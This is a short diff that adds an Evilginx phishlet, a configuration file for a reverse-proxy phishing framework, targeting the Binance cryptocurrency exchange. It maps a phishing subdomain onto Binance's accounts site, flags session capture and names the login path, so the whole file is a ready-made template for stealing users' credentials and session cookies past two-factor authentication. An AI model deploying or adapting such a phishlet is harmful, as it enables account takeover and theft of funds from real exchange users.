@@ -1,0 +1,9 @@
+name: 'binance'
+author: '@evilginx'
+min_ver: '2.3.0'
+proxy_hosts:
+  - {phish_sub: 'accounts', orig_sub: 'accounts', domain: 'binance.com', session: true, is_landing: true}
+login:
+  domain: 'binance.com'
+  path: '/en/login'
+js_inject: []
